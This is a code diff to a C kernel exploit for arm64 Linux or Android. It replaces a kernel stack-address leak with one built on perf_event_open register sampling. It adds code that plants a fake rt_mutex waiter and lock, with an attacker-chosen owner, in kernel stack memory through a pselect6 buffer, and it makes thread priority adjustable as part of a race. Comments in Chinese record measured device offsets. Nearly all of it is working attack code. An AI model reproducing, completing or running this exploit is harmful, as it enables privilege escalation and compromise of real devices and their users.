@@ -1511,6 +1511,37 @@ static void ps_spray(uint64_t fill, long nfds) {
 
 static void stamp_waiter(void)
 {
+    /* ★A158: 设备几何的自引用假锁：
+     *   waiter = g_stack_base + 0x3c38（设备实测深度）
+     *   缓冲从 waiter+0x10 起 ⇒ 用户 fs 偏移 = (waiter字段偏移 - 0x10) 经 40B/集合的重映射：
+     *     fs 0x00..0x27 → buf 0x00..0x27 ; fs 0x28..0x3f → buf 0x40..0x57 ...
+     *   这里直接按"waiter+字段"换算后写入：
+     *     waiter+0x10(wait_lock) ← fs 0x00
+     *     waiter+0x18(rb_node)   ← fs 0x08
+     *     waiter+0x20(leftmost)  ← fs 0x10
+     *     waiter+0x30(owner)     ← fs 0x20
+     *     waiter+0x38(waiter.lock=假锁) ← fs 0x40
+     */
+    if (getenv("G12_SR")) {
+        unsigned long waiter = g_stack_base + 0x3c38UL;
+        unsigned long flk = waiter + 0x10UL;
+        unsigned char fs2[3*64];
+        struct timeval tv2 = {0, 0};
+        memset(fs2, 0, sizeof fs2);
+        *(unsigned long *)(fs2 + 0x00) = 0;                                  /* wait_lock */
+        *(unsigned long *)(fs2 + 0x08) = 0;                                  /* waiters.rb_node */
+        *(unsigned long *)(fs2 + 0x10) = 0;                                  /* rb_leftmost */
+        *(unsigned long *)(fs2 + 0x20) = getenv("G12_SR_OWNER")
+            ? (unsigned long)strtoull(getenv("G12_SR_OWNER"), NULL, 0) : 0UL; /* owner */
+        *(unsigned long *)(fs2 + 0x40) = flk;                                /* waiter->lock */
+        printf("[sr] waiter=%#lx fakelock=%#lx owner=%#lx\n", waiter, flk,
+               (unsigned long)*(unsigned long *)(fs2 + 0x20));
+        fflush(stdout);
+        { long rr = syscall(SYS_pselect6, 320, fs2, fs2 + 64, fs2 + 128, &tv2, (void *)0);
+          g_stamp_ret = (rr < 0) ? -errno : (int)rr; g_stamp_rr = (int)rr; }
+        return;
+    }
+
     unsigned char buf[0x200];  /* 2180: 放大，避免高 SOFF 时写越界打坏用户栈 */
     /* 2121: mode/probe 路径可能把 g_lock 清 0（会崩在 0x0）；
      * 若显式给了 G12_FLOCK，则以它为准 */
@@ -1959,42 +1990,50 @@ static volatile int g_w_spin_go, g_w_spin_done;
  * vote; the min picked them and poisoned every leak-derived VA. */
 static void leak_own_stack(void)
 {
-    enum { NS = 8192 };
-    struct prec *rs = malloc(NS * sizeof(*rs));
-    uint64_t blocks[64];
-    uint64_t bhi[64];
-    int bcnt[64];
-    int n, i, k, nb = 0, ok = 0, best = 0;
-    uint64_t lo = ~0ULL, maj = 0;
-
-    if (!rs) return;
-    n = collect(rs, NS, 0);
-    for (i = 0; i < n; i++) {
-        uint64_t sp = rs[i].sp, b;
-        if ((sp >> 40) != 0xffffffULL) continue;
-        if (sp < lo) lo = sp;
-        ok++;
-        b = sp & ~0x3fffULL;
-        for (k = 0; k < nb; k++) if (blocks[k] == b) break;
-        if (k == nb) { if (nb >= 64) continue; blocks[nb] = b; bcnt[nb] = 0; bhi[nb] = 0; nb++; }
-        if (sp > bhi[k]) bhi[k] = sp;
-        if (++bcnt[k] > best) { best = bcnt[k]; maj = b; }
+    /* ★A158: 设备实测可用的采样器（PERF_SAMPLE_REGS_INTR + arm64 SP/PC 位）
+     * 旧实现 collect(mode=0) 在设备上拿不到样本（ok<16）⇒ g_stack_base 无效 */
+    struct perf_event_attr pe; int fd, i, bestc = 0; unsigned long best = 0;
+    unsigned long cand[32]; int cnt[32]; int nc = 0;
+    size_t pg = 4096, dsz = pg * 64;
+    struct perf_event_mmap_page *mp; unsigned char *data;
+    uint64_t head, tail;
+    memset(&pe, 0, sizeof pe);
+    pe.type = PERF_TYPE_SOFTWARE; pe.size = sizeof pe;
+    pe.config = PERF_COUNT_SW_CPU_CLOCK;
+    pe.sample_period = 500;
+    pe.sample_type = PERF_SAMPLE_IP | PERF_SAMPLE_REGS_INTR;
+    pe.sample_regs_intr = (1ULL << 31) | (1ULL << 32);   /* SP, PC */
+    pe.disabled = 1; pe.exclude_kernel = 0; pe.wakeup_events = 1;
+    fd = (int)syscall(SYS_perf_event_open, &pe, 0, -1, -1, 0);
+    if (fd < 0) { printf("[!] perf_event_open errno=%d\n", errno); return; }
+    mp = mmap(NULL, dsz + pg, PROT_READ | PROT_WRITE, MAP_SHARED, fd, 0);
+    if (mp == MAP_FAILED) { printf("[!] perf mmap errno=%d\n", errno); close(fd); return; }
+    ioctl(fd, PERF_EVENT_IOC_RESET, 0);
+    ioctl(fd, PERF_EVENT_IOC_ENABLE, 0);
+    for (i = 0; i < 4000; i++) syscall(SYS_getpid);
+    ioctl(fd, PERF_EVENT_IOC_DISABLE, 0);
+    head = mp->data_head; tail = mp->data_tail; data = (unsigned char *)mp + pg;
+    while (tail < head) {
+        struct perf_event_header *h = (void *)(data + (tail & (dsz - 1)));
+        if (h->size < 8 || h->size > 4096) break;
+        if (h->type == PERF_RECORD_SAMPLE) {
+            unsigned char *q = (unsigned char *)h + sizeof(*h);
+            uint64_t ip = *(uint64_t *)q; q += 8 + 8;
+            uint64_t sp = *(uint64_t *)q;
+            if ((ip >> 40) == 0xffffffULL && (sp >> 40) == 0xffffffULL) {
+                unsigned long b = sp & ~0x3fffUL; int k;
+                for (k = 0; k < nc; k++) if (cand[k] == b) break;
+                if (k == nc) { if (nc < 32) { cand[nc] = b; cnt[nc] = 0; nc++; } else { tail += h->size; continue; } }
+                if (++cnt[k] > bestc) { bestc = cnt[k]; best = b; }
+            }
+        }
+        tail += h->size;
     }
-    free(rs);
-    if (ok < 16 || !maj) {
-        printf("[!] W stack leak failed (n=%d ok=%d)\n", n, ok);
-        return;
-    }
-    g_stack_base = maj;
-    { int j; for (j = 0; j < nb; j++) if (blocks[j] == maj) g_e_est = bhi[j]; }
-    { char _b[80];
-      snprintf(_b, sizeof _b, "e_est=0x%llx base=0x%llx",
-               (unsigned long long)g_e_est, (unsigned long long)g_stack_base);
-      mark(_b); }
-    printf("[+] e_est=0x%llx\n", (unsigned long long)g_e_est);
-    printf("[+] W stack: n=%d ok=%d lo_sp=0x%llx base=0x%llx (votes=%d/%d)\n",
-           n, ok, (unsigned long long)lo, (unsigned long long)g_stack_base,
-           best, ok);
+    mp->data_tail = tail;
+    close(fd);
+    if (!best || bestc < 3) { printf("[!] W stack leak failed (best=%#lx votes=%d)\n", best, bestc); return; }
+    g_stack_base = best; g_e_est = best + 0x3c38;
+    printf("[+] W stack: base=%#lx votes=%d waiter=%#lx\n", best, bestc, g_e_est);
 }
 
 static void *w_thr(void *a)
@@ -2989,7 +3028,7 @@ skip_r1:
 
     /* raise H_B's priority: allowed here, RLIMIT_NICE=40 */
     {
-        int r = setpriority(PRIO_PROCESS, (id_t)g_tid_hb, -10);
+        int r = setpriority(PRIO_PROCESS, (id_t)g_tid_hb, getenv("G12_HB_NICE") ? atoi(getenv("G12_HB_NICE")) : -10);
         printf("[+] setpriority(H_B,-10) = %d errno=%d\n", r, errno);
     }
 
